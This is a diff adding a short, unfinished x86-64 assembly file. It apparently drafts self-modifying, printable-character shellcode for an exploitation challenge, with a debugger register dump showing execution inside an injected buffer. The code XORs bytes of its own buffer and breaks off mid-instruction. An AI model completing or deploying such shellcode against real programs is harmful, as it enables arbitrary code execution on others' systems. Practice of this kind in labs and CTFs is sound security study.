@@ -1,0 +1,37 @@
+#include <sys/syscall.h>
+
+.intel_syntax noprefix
+
+.globl main
+.type  main, @function
+
+/**
+ RAX  0
+ RBX  0x17
+ RCX  0x409cf0 ◂— 0
+ RDX  0x4050a0 (buf) ◂— push rdx /* 0x3c203c203c525f52; 'R_R< < < < < < < < < < ' 
+ RDI  0
+ RSI  0x409be0 ◂— 1
+ R8   0x4098f9 ◂— 0
+ R9   7
+ R10  0x409bf0 —▸ 0x4098f9 ◂— 0
+ R11  0x656418a22530e6e8
+ R12  1
+ R13  0
+ R14  0x403df0 (__do_global_dtors_aux_fini_array_entry) —▸ 0x401280 (__do_global_dtors_aux) ◂— endbr64 
+ R15  0x7ffff7ffd000 (_rtld_global) —▸ 0x7ffff7ffe2e0 ◂— 0
+ RBP  0x7fffffffe330 —▸ 0x7fffffffe3d0 —▸ 0x7fffffffe430 ◂— 0*RSP  0x7fffffffe308 —▸ 0x4015a8 (main+406) ◂— mov eax, 0
+*RIP  0x4050a0 (buf) ◂— push rdx /* 0x3c203c203c525f52; 'R_R< < < < < < < < < < ' 
+*/
+
+main:
+  push rax  # 0 
+  push rax  # 0
+  push rax  # 0
+  push rdx  # (buf address)
+  pop rdi   # rdi = buff address, 0x4050a0
+  xor BYTE PTR [rdi],bh # edit the first byte of the buffer to be different
+  
+  xor BYTE PTR 
+
+  
